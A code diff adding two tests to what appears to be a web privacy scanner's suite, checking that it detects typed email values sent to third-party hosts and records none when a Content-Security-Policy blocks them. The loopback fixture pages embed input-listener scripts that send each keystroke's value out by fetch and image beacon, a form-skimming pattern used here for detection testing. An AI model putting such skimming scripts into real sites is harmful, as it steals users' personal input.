@@ -3947,3 +3947,155 @@ test("busy WebSockets before typing do not exhaust active-input typing coverage 
   assert.equal(leaks.length, 1, "active-input WS typing transmission must be caught even after 200 prior frames");
   assert.equal(leaks[0].transport, "websocket");
 });
+
+test("real Chromium CSP-blocked typing request never hits server and produces zero leaks or third-party contacts", async (t) => {
+  let thirdPartyHits = 0;
+  const thirdPartyServer = http.createServer((_req, res) => {
+    thirdPartyHits += 1;
+    res.writeHead(204, { "Access-Control-Allow-Origin": "*" });
+    res.end();
+  });
+  await new Promise<void>((resolve) => thirdPartyServer.listen(0, "127.0.0.1", () => resolve()));
+  const tpPort = (thirdPartyServer.address() as { port: number }).port;
+
+  const firstPartyServer = http.createServer((_req, res) => {
+    res.writeHead(200, {
+      "Content-Type": "text/html; charset=utf-8",
+      "Content-Security-Policy": "default-src 'self' 'unsafe-inline'; connect-src 'self'; img-src 'self'"
+    });
+    res.end(`<!doctype html><html lang="en"><body>
+      <h1>CSP Typing Fixture</h1>
+      <form><input id="email" type="email" name="email" style="width:220px;height:32px;" /></form>
+      <script>
+        document.getElementById("email").addEventListener("input", (e) => {
+          const v = e.target.value;
+          if (!v) return;
+          fetch("http://localhost:${tpPort}/csp-fetch?e=" + encodeURIComponent(v), {
+            method: "POST",
+            mode: "no-cors",
+            body: "email=" + encodeURIComponent(v)
+          }).catch(() => {});
+          const img = new Image();
+          img.src = "http://localhost:${tpPort}/csp-img?e=" + encodeURIComponent(v);
+        });
+      </script>
+    </body></html>`);
+  });
+  await new Promise<void>((resolve) => firstPartyServer.listen(0, "127.0.0.1", () => resolve()));
+  const fpPort = (firstPartyServer.address() as { port: number }).port;
+
+  t.after(async () => {
+    await closeSharedBrowserV3();
+    await new Promise<void>((resolve) => firstPartyServer.close(() => resolve()));
+    await new Promise<void>((resolve) => thirdPartyServer.close(() => resolve()));
+  });
+
+  const report = await scanSiteV3(
+    {
+      url: `http://127.0.0.1:${fpPort}/`,
+      scrollCheck: false,
+      activeInputProbe: true,
+      policyCheck: false
+    },
+    {
+      allowLoopbackFixture: true,
+      passiveDwellMs: 250,
+      inputDwellMs: 400,
+      resolveCnameChain: async () => ({ chain: [], terminated: true })
+    }
+  );
+
+  assert.equal(thirdPartyHits, 0, "CSP must block both third-party requests before reaching the test server");
+  assert.deepEqual(validateScanReportV3(report), []);
+  assert.equal(report.leadArm.loadOutcome, "ok");
+  assert.equal(report.leadArm.probes.network.status, "complete");
+  assert.equal(report.leadArm.probes.keystrokes.status, "complete");
+  assert.equal(report.leadArm.keystrokes.fieldsTyped, 1);
+  assert.equal(
+    report.leadArm.keystrokes.leaks.length,
+    0,
+    `CSP-blocked request must never emit a typing leak: ${JSON.stringify(report.leadArm.keystrokes.leaks)}`
+  );
+  assert.equal(report.leadArm.summary.thirdPartyDomains, 0);
+  assert.equal(report.leadArm.summary.thirdPartyRequests, 0);
+  assert.equal(report.leadArm.network.some((r) => r.thirdParty), false);
+});
+
+test("real Chromium redirected GET carrying typed value to third party and back to first party records both typing leak and third-party contact", async (t) => {
+  const thirdPartyReceivedUrls: string[] = [];
+  let fpPort = 0;
+
+  const thirdPartyServer = http.createServer((req, res) => {
+    thirdPartyReceivedUrls.push(req.url ?? "");
+    res.writeHead(302, {
+      Location: `http://127.0.0.1:${fpPort}/bounce-done`,
+      "Access-Control-Allow-Origin": "*"
+    });
+    res.end();
+  });
+  await new Promise<void>((resolve) => thirdPartyServer.listen(0, "127.0.0.1", () => resolve()));
+  const tpPort = (thirdPartyServer.address() as { port: number }).port;
+
+  const firstPartyServer = http.createServer((req, res) => {
+    if (req.url?.startsWith("/bounce-done")) {
+      res.writeHead(200, { "Content-Type": "text/plain", "Access-Control-Allow-Origin": "*" });
+      res.end("ok");
+      return;
+    }
+    res.writeHead(200, { "Content-Type": "text/html; charset=utf-8" });
+    res.end(`<!doctype html><html lang="en"><body>
+      <h1>Redirected GET Typing Fixture</h1>
+      <form><input id="email" type="email" name="email" style="width:220px;height:32px;" /></form>
+      <script>
+        document.getElementById("email").addEventListener("input", (e) => {
+          const v = e.target.value;
+          if (!v) return;
+          fetch("http://localhost:${tpPort}/collect?email=" + encodeURIComponent(v)).catch(() => {});
+        });
+      </script>
+    </body></html>`);
+  });
+  await new Promise<void>((resolve) => firstPartyServer.listen(0, "127.0.0.1", () => resolve()));
+  fpPort = (firstPartyServer.address() as { port: number }).port;
+
+  t.after(async () => {
+    await closeSharedBrowserV3();
+    await new Promise<void>((resolve) => firstPartyServer.close(() => resolve()));
+    await new Promise<void>((resolve) => thirdPartyServer.close(() => resolve()));
+  });
+
+  const report = await scanSiteV3(
+    {
+      url: `http://127.0.0.1:${fpPort}/`,
+      scrollCheck: false,
+      activeInputProbe: true,
+      policyCheck: false
+    },
+    {
+      allowLoopbackFixture: true,
+      passiveDwellMs: 250,
+      inputDwellMs: 400,
+      resolveCnameChain: async () => ({ chain: [], terminated: true })
+    }
+  );
+
+  assert.ok(
+    thirdPartyReceivedUrls.some((u) => u.startsWith("/collect?email=")),
+    `third-party server must receive the typed GET before redirecting: ${JSON.stringify(thirdPartyReceivedUrls)}`
+  );
+  assert.deepEqual(validateScanReportV3(report), []);
+  assert.equal(report.leadArm.loadOutcome, "ok");
+  assert.equal(report.leadArm.probes.network.status, "complete");
+  assert.equal(report.leadArm.probes.keystrokes.status, "complete");
+  assert.equal(report.leadArm.keystrokes.fieldsTyped, 1);
+  assert.ok(
+    report.leadArm.keystrokes.leaks.some((l) => l.domain === "localhost" && l.transport === "http-url"),
+    `redirected GET must report typing leak to localhost: ${JSON.stringify(report.leadArm.keystrokes.leaks)}`
+  );
+  assert.ok(report.leadArm.summary.keystrokeLeaksCount >= 1);
+  assert.ok(
+    report.leadArm.summary.thirdPartyDomains >= 1,
+    `third-party redirect hop must count toward thirdPartyDomains: ${JSON.stringify(report.leadArm.summary)}`
+  );
+  assert.ok(report.leadArm.summary.thirdPartyRequests >= 1);
+});
